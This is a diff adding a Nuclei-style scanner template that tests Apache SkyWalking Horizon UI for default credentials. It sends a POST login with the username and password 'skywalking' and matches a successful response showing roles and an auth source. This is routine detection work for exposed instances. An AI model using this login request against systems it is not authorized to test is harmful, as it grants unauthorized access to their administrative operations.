@@ -1,0 +1,41 @@
+id: apache-skywalking-default-login
+name: Apache SkyWalking Horizon UI - Default Login
+author: icarot
+severity: high
+description: Apache SkyWalking next-generation UI (Horizon). An attacker can execute unauthorized operations.
+tags:
+- apache
+- skywalking-horizon-ui
+- default-login
+- nuclei
+references:
+- https://github.com/apache/skywalking-horizon-ui
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/auth/login HTTP/1.1
+
+    Host: {{Host}}
+
+    content-type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}"}'
+  attack: pitchfork
+  payloads:
+    username:
+    - skywalking
+    password:
+    - skywalking
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - '"username":"skywalking"'
+    - '"authSource":'
+    - '"roles":'
+  - type: status
+    status:
+    - 200
